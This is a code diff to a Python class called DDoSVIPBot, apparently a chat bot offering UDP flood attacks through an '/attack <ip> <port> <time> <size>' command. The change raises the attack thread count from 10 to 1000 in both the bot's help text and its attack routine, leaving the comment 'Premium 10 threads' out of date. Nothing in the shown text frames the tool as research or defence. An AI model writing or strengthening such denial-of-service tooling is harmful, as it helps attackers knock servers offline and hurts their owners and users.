@@ -30,7 +30,7 @@ class DDoSVIPBot:
 
 🎯 Exclusive UDP Hex Method
 ⚡ High Performance Engine
-🔥 10 Threads Auto-Scaling
+🔥 1000 Threads Auto-Scaling
 
 📋 Available Commands:
 ├── /attack <ip> <port> <time> <size>
@@ -83,7 +83,7 @@ class DDoSVIPBot:
         start_time = time.time()
         end_time = start_time + duration
         packet_count = 0
-        thread_count = 10  # Premium 10 threads
+        thread_count = 1000  # Premium 10 threads
         
         # Store attack info
         self.running_attacks[attack_id] = {
